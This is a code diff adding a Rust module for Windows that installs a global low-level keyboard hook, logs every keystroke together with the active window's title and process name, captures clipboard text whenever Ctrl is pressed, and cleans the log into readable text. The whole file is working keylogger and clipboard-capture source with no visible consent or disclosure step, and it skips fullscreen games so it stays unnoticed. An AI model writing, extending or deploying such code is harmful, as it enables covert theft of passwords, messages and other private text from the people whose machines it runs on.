@@ -1,0 +1,516 @@
+//! Global keyboard hook, keylog sanitizer, clipboard watcher and active-window info.
+
+use crate::globals;
+use crate::utils::{self, log_message};
+use chrono::Local;
+use regex::Regex;
+use std::io::Write;
+use std::sync::atomic::Ordering;
+use std::sync::OnceLock;
+use std::time::{Duration, Instant};
+use windows_sys::Win32::Foundation::{CloseHandle, LPARAM, LRESULT, RECT, WPARAM};
+use windows_sys::Win32::System::DataExchange::{
+    CloseClipboard, GetClipboardData, OpenClipboard,
+};
+use windows_sys::Win32::System::Memory::{GlobalLock, GlobalUnlock};
+use windows_sys::Win32::System::Threading::{OpenProcess, QueryFullProcessImageNameW};
+use windows_sys::Win32::UI::Shell::SHQueryUserNotificationState;
+use windows_sys::Win32::UI::Input::KeyboardAndMouse::{
+    GetKeyboardLayout, GetKeyboardState, ToUnicodeEx,
+};
+use windows_sys::Win32::UI::WindowsAndMessaging::*;
+
+// ---------------------------------------------------------------------------
+// Keylog text sanitizer (mirrors process_keylog_text)
+// ---------------------------------------------------------------------------
+
+pub fn process_keylog_text(raw_text: &str) -> String {
+    if raw_text.is_empty() {
+        return String::new();
+    }
+    // 1. Drop control chars except \n \r \t
+    let mut cleaned: String = raw_text
+        .chars()
+        .filter(|c| (*c as u32) >= 32 || *c == '\n' || *c == '\r' || *c == '\t')
+        .collect();
+
+    // 2. Drop literal \xNN escapes for control chars (except 09, 0a, 0d)
+    for code in 0..32u32 {
+        if code == 9 || code == 10 || code == 13 {
+            continue;
+        }
+        let ch = char::from_u32(code).unwrap_or('\0').to_string();
+        cleaned = cleaned.replace(&ch, "");
+        cleaned = cleaned.replace(&format!("\\x{:02x}", code), "");
+        cleaned = cleaned.replace(&format!("\\x{:02X}", code), "");
+    }
+
+    // 3. Remove noise tokens (bracketed or whole-word, case-insensitive)
+    let noises = [
+        "esc", "caps_lock", "right_shift", "left_shift", "right_alt", "left_alt",
+        "ctrlc", "ctrlv", "ctrlz", "alttab", "print_screen", "backspace",
+        "left_windows", "end", "delete", "ctrl",
+    ];
+    for token in noises.iter() {
+        let t = regex::escape(token);
+        let bracketed = Regex::new(&format!("(?i)\\[{}\\]", t)).unwrap();
+        cleaned = bracketed.replace_all(&cleaned, "").to_string();
+        let word = Regex::new(&format!("(?i)\\b{}\\b", t)).unwrap();
+        cleaned = word.replace_all(&cleaned, "").to_string();
+    }
+
+    // 4. Compress consecutive [⌫] tokens into [⌫N]
+    static BS_RE: OnceLock<Regex> = OnceLock::new();
+    let bs_re = BS_RE.get_or_init(|| Regex::new(r"(?:\[⌫\])+").unwrap());
+    cleaned = bs_re
+        .replace_all(&cleaned, |caps: &regex::Captures| {
+            let m = caps.get(0).map(|m| m.as_str()).unwrap_or("");
+            let count = m.matches("[⌫]").count();
+            if count > 1 {
+                format!("[⌫{}]", count)
+            } else {
+                "[⌫]".to_string()
+            }
+        })
+        .to_string();
+
+    // 5. Replace bracketed special tokens
+    let specials = [
+        (r"(?i)\[enter\]", "\n"),
+        (r"(?i)\[space\]", " "),
+        (r"(?i)\[tab\]", "[tab]"),
+        (r"(?i)\[shift2\]", "@"),
+        (r"(?i)\[shift4\]", "$"),
+    ];
+    for (pattern, replacement) in specials.iter() {
+        if let Ok(re) = Regex::new(pattern) {
+            cleaned = re.replace_all(&cleaned, *replacement).to_string();
+        }
+    }
+
+    // 6. HTML-escape (quotes untouched)
+    utils::html_escape(&cleaned)
+}
+
+// ---------------------------------------------------------------------------
+// Virtual-key -> pynput style key name / character
+// ---------------------------------------------------------------------------
+
+fn special_key_name(vk: u32) -> Option<&'static str> {
+    match vk {
+        0x11 | 0xA2 | 0xA3 => Some("Key.ctrl_l"),
+        0x1B => Some("Key.esc"),
+        0x14 => Some("Key.caps_lock"),
+        0x10 | 0xA0 | 0xA1 => Some("Key.shift"),
+        0x12 | 0xA4 | 0xA5 => Some("Key.alt"),
+        0x5B => Some("Key.cmd_l"),
+        0x5C | 0x5D => Some("Key.cmd_r"),
+        0x0D => Some("Key.enter"),
+        0x20 => Some("Key.space"),
+        0x09 => Some("Key.tab"),
+        0x08 => Some("Key.backspace"),
+        0x23 => Some("Key.end"),
+        0x2E => Some("Key.delete"),
+        0x2C => Some("Key.print_screen"),
+        0x21 => Some("Key.page_up"),
+        0x22 => Some("Key.page_down"),
+        0x24 => Some("Key.home"),
+        0x25 => Some("Key.left"),
+        0x26 => Some("Key.up"),
+        0x27 => Some("Key.right"),
+        0x28 => Some("Key.down"),
+        0x2D => Some("Key.insert"),
+        0x90 => Some("Key.num_lock"),
+        0x91 => Some("Key.scroll_lock"),
+        0x13 => Some("Key.pause"),
+        _ => None,
+    }
+}
+
+fn vk_to_char(vk: u32, scan: u32) -> Option<char> {
+    unsafe {
+        let mut state = [0u8; 256];
+        if GetKeyboardState(state.as_mut_ptr()) == 0 {
+            return None;
+        }
+        let mut buf = [0u16; 8];
+        let hkl = GetKeyboardLayout(0);
+        let n = ToUnicodeEx(vk, scan, state.as_ptr(), buf.as_mut_ptr(), 8, 0, hkl);
+        if n == 1 {
+            char::from_u32(buf[0] as u32)
+        } else {
+            None
+        }
+    }
+}
+
+/// Fallback for the `<vk>` tokens pynput emits when a key has no character
+/// (e.g. numpad digits while NumLock is off).
+fn numpad_token(vk: u32) -> Option<&'static str> {
+    match vk {
+        96..=105 => match vk - 96 {
+            0 => Some("0"),
+            1 => Some("1"),
+            2 => Some("2"),
+            3 => Some("3"),
+            4 => Some("4"),
+            5 => Some("5"),
+            6 => Some("6"),
+            7 => Some("7"),
+            8 => Some("8"),
+            _ => Some("9"),
+        },
+        110 => Some("."),
+        107 => Some("+"),
+        109 => Some("-"),
+        106 => Some("*"),
+        111 => Some("/"),
+        _ => None,
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Active window info
+// ---------------------------------------------------------------------------
+
+pub fn get_active_window_cached() -> (String, String, bool) {
+    let now = Instant::now();
+    {
+        let cache = globals::g().window_cache.lock().unwrap();
+        if let Some((ts, val)) = &*cache {
+            if now.duration_since(*ts) < Duration::from_millis(1000) {
+                return val.clone();
+            }
+        }
+    }
+    let value = get_active_window_info();
+    *globals::g().window_cache.lock().unwrap() = Some((now, value.clone()));
+    value
+}
+
+fn get_active_window_info() -> (String, String, bool) {
+    unsafe {
+        let hwnd = GetForegroundWindow();
+        if hwnd.is_null() {
+            return (String::new(), String::new(), false);
+        }
+        let mut title = String::new();
+        let len = GetWindowTextLengthW(hwnd);
+        if len > 0 {
+            let mut buf: Vec<u16> = vec![0u16; (len + 1) as usize];
+            let n = GetWindowTextW(hwnd, buf.as_mut_ptr(), len + 1);
+            if n > 0 {
+                title = String::from_utf16_lossy(&buf[..n as usize]).trim().to_string();
+            }
+        }
+
+        let mut pid: u32 = 0;
+        GetWindowThreadProcessId(hwnd, &mut pid);
+        let mut proc_name = String::new();
+        if pid != 0 {
+            let h = OpenProcess(0x1000 | 0x0400, 0, pid);
+            if !h.is_null() {
+                let mut name_buf = [0u16; 1024];
+                let mut size: u32 = 1024;
+                if QueryFullProcessImageNameW(h, 0, name_buf.as_mut_ptr(), &mut size) != 0 {
+                    let full = String::from_utf16_lossy(&name_buf[..size as usize]);
+                    proc_name = utils::basename(&full);
+                }
+                CloseHandle(h);
+            }
+        }
+
+        // Fullscreen game / D3D / presentation mode check
+        let mut is_game = false;
+        let mut pstate: i32 = 0;
+        if SHQueryUserNotificationState(&mut pstate) == 0 && (pstate == 2 || pstate == 3) {
+            is_game = true;
+        }
+        if !is_game {
+            let mut rect: RECT = std::mem::zeroed();
+            if GetWindowRect(hwnd, &mut rect) != 0 {
+                let screen_w = GetSystemMetrics(SM_CXSCREEN);
+                let screen_h = GetSystemMetrics(SM_CYSCREEN);
+                let w = rect.right - rect.left;
+                let h = rect.bottom - rect.top;
+                let style = GetWindowLongW(hwnd, GWL_STYLE);
+                const WS_CAPTION: i32 = 0x00C0_0000;
+                if w >= screen_w && h >= screen_h && (style & WS_CAPTION) == 0 {
+                    let ignored = [
+                        "explorer.exe",
+                        "progman",
+                        "searchhost.exe",
+                        "shellexperiencehost.exe",
+                        "startmenuexperiencehost.exe",
+                        "",
+                    ];
+                    let lower = proc_name.to_lowercase();
+                    if !ignored.contains(&lower.as_str()) {
+                        is_game = true;
+                    }
+                }
+            }
+        }
+        (proc_name, title, is_game)
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Clipboard watcher
+// ---------------------------------------------------------------------------
+
+pub fn get_clipboard() -> String {
+    unsafe {
+        if OpenClipboard(std::ptr::null_mut()) == 0 {
+            return String::new();
+        }
+        let mut out = String::new();
+        let h = GetClipboardData(13); // CF_UNICODETEXT
+        if !h.is_null() {
+            let ptr = GlobalLock(h) as *const u16;
+            if !ptr.is_null() {
+                let mut len = 0usize;
+                while *ptr.add(len) != 0 && len < 1_000_000 {
+                    len += 1;
+                }
+                if len > 0 {
+                    let slice = std::slice::from_raw_parts(ptr, len);
+                    out = String::from_utf16_lossy(slice);
+                }
+                GlobalUnlock(h);
+            }
+        }
+        CloseClipboard();
+        out.trim().to_string()
+    }
+}
+
+fn check_clipboard_async() {
+    if globals::is_paused() {
+        return;
+    }
+    std::thread::sleep(Duration::from_millis(250));
+    let content = get_clipboard();
+    if content.is_empty() {
+        return;
+    }
+    let last = globals::g().last_clipboard.lock().unwrap().clone();
+    if content == last {
+        return;
+    }
+    if content.chars().count() > 500 {
+        return;
+    }
+    *globals::g().last_clipboard.lock().unwrap() = content.clone();
+    let stamp = Local::now().format("%H:%M:%S").to_string();
+    if let Ok(mut f) = std::fs::OpenOptions::new()
+        .create(true)
+        .append(true)
+        .open(utils::keylog_buffer_path())
+    {
+        let _ = f.write_all(
+            format!("\n\n[CLIPBOARD COPIED - {}]\n{}\n\n", stamp, content).as_bytes(),
+        );
+        log_message(&format!(
+            "Clipboard captured: {} characters",
+            content.chars().count()
+        ));
+    }
+}
+
+/// Debounced clipboard capture: at most one check in flight at a time.
+pub fn schedule_clipboard_check() {
+    if globals::is_paused() {
+        return;
+    }
+    if globals::g()
+        .clipboard_busy
+        .compare_exchange(false, true, Ordering::SeqCst, Ordering::SeqCst)
+        .is_err()
+    {
+        return;
+    }
+    std::thread::spawn(|| {
+        check_clipboard_async();
+        globals::g().clipboard_busy.store(false, Ordering::SeqCst);
+    });
+}
+
+// ---------------------------------------------------------------------------
+// Key press handling (mirrors on_press)
+// ---------------------------------------------------------------------------
+
+pub fn on_press(vk: u32, scan: u32) {
+    if globals::is_paused() {
+        return;
+    }
+    let (proc_name, title, is_game) = get_active_window_cached();
+    if is_game {
+        return;
+    }
+
+    let mut key_str: String = match special_key_name(vk) {
+        Some(name) => name.to_string(),
+        None => match vk_to_char(vk, scan) {
+            Some(c) => c.to_string(),
+            None => match numpad_token(vk) {
+                Some(tok) => tok.to_string(),
+                None => return,
+            },
+        },
+    };
+
+    // Ignore non-ASCII characters (Vietnamese accented characters / Unicode)
+    if key_str.chars().count() == 1 {
+        let code = key_str.chars().next().unwrap() as u32;
+        if code >= 128 {
+            return;
+        }
+    }
+
+    if key_str == "Key.ctrl_l" || key_str == "Key.ctrl_r" || key_str == "Key.ctrl" {
+        schedule_clipboard_check();
+        return;
+    }
+
+    if matches!(
+        key_str.as_str(),
+        "Key.esc"
+            | "Key.caps_lock"
+            | "Key.shift"
+            | "Key.shift_l"
+            | "Key.shift_r"
+            | "Key.alt"
+            | "Key.alt_l"
+            | "Key.alt_r"
+            | "Key.alt_gr"
+            | "Key.cmd"
+            | "Key.cmd_l"
+            | "Key.cmd_r"
+    ) {
+        return;
+    }
+
+    key_str = match key_str.as_str() {
+        "Key.enter" => "[enter]".to_string(),
+        "Key.space" => "[space]".to_string(),
+        "Key.tab" => "[tab]".to_string(),
+        "Key.backspace" => "[⌫]".to_string(),
+        "Key.end" => "[end]".to_string(),
+        "Key.delete" => "[delete]".to_string(),
+        "Key.print_screen" => "[print_screen]".to_string(),
+        "\u{3}" | "\\x03" | "\u{16}" | "\\x16" | "\u{1a}" | "\\x1a" | "\u{1}" | "\\x01"
+        | "\u{18}" | "\\x18" => return,
+        other => other.to_string(),
+    };
+
+    if key_str.starts_with("Key.") {
+        return;
+    }
+
+    if key_str.chars().count() == 1 {
+        let code = key_str.chars().next().unwrap() as u32;
+        if code < 32 && !matches!(key_str.as_str(), "\n" | "\r" | "\t") {
+            return;
+        }
+    }
+
+    write_keylog(&proc_name, &title, &key_str);
+}
+
+fn write_keylog(proc_name: &str, title: &str, key_str: &str) {
+    let mut header_text = String::new();
+    let mut clean_title = title.trim().to_string();
+    let proc_base = proc_name.to_lowercase().replace(".exe", "");
+    if clean_title.contains(" | ") {
+        let mut parts = clean_title.splitn(2, " | ");
+        let first = parts.next().unwrap_or("").to_string();
+        let rest = parts.next().unwrap_or("").to_string();
+        let first_l = first.to_lowercase();
+        if first_l.ends_with(".exe") || (!proc_name.is_empty() && first_l == proc_base) {
+            clean_title = rest.trim().to_string();
+        }
+    } else if clean_title.contains(" - ")
+        && !proc_base.is_empty()
+        && clean_title
+            .to_lowercase()
+            .starts_with(&format!("{} - ", proc_base))
+    {
+        if let Some(idx) = clean_title.find(" - ") {
+            clean_title = clean_title[idx + 3..].trim().to_string();
+        }
+    }
+
+    let display_title = if !clean_title.is_empty() {
+        clean_title
+    } else if proc_name.to_lowercase().ends_with(".exe") && proc_name.len() >= 4 {
+        proc_name[..proc_name.len() - 4].to_string()
+    } else {
+        proc_name.to_string()
+    };
+
+    if !display_title.is_empty() {
+        let mut last = globals::g().last_window.lock().unwrap();
+        if *last != display_title {
+            *last = display_title.clone();
+            header_text = format!("\n\n[{}]\n", display_title);
+        }
+    }
+
+    if let Ok(mut f) = std::fs::OpenOptions::new()
+        .create(true)
+        .append(true)
+        .open(utils::keylog_buffer_path())
+    {
+        if !header_text.is_empty() {
+            let _ = f.write_all(header_text.as_bytes());
+        }
+        let _ = f.write_all(key_str.as_bytes());
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Low-level keyboard hook (mirrors pynput Listener + win32_event_filter)
+// ---------------------------------------------------------------------------
+
+unsafe extern "system" fn keyboard_proc(code: i32, wparam: WPARAM, lparam: LPARAM) -> LRESULT {
+    if code >= 0 {
+        let kb = *(lparam as *const KBDLLHOOKSTRUCT);
+        let msg = wparam as u32;
+        if msg == WM_KEYDOWN || msg == WM_SYSKEYDOWN {
+            // LLKHF_INJECTED (0x10) / LLKHF_LOWER_IL_INJECTED (0x02): ignore synthetic presses
+            if (kb.flags & 0x12) == 0 {
+                let vk = kb.vkCode;
+                let scan = kb.scanCode;
+                let _ = std::panic::catch_unwind(|| on_press(vk, scan));
+            }
+        }
+    }
+    CallNextHookEx(std::ptr::null_mut(), code, wparam, lparam)
+}
+
+/// Runs the message loop that keeps the low-level hook alive. Returns when the hook
+/// could not be installed or the loop ended, so the supervisor can restart it.
+pub fn keylog_thread() {
+    log_message("Keylogger listener thread started");
+    let buffer_path = utils::keylog_buffer_path();
+    if !std::path::Path::new(&buffer_path).exists() {
+        let _ = std::fs::write(&buffer_path, "");
+    }
+
+    unsafe {
+        let hook = SetWindowsHookExW(WH_KEYBOARD_LL, Some(keyboard_proc), std::ptr::null_mut(), 0);
+        if hook.is_null() {
+            log_message("SetWindowsHookExW(WH_KEYBOARD_LL) failed");
+            std::thread::sleep(Duration::from_secs(5));
+            return;
+        }
+        let mut msg: MSG = std::mem::zeroed();
+        while GetMessageW(&mut msg, std::ptr::null_mut(), 0, 0) > 0 {
+            TranslateMessage(&msg);
+            DispatchMessageW(&msg);
+        }
+        UnhookWindowsHookEx(hook);
+    }
+}
+
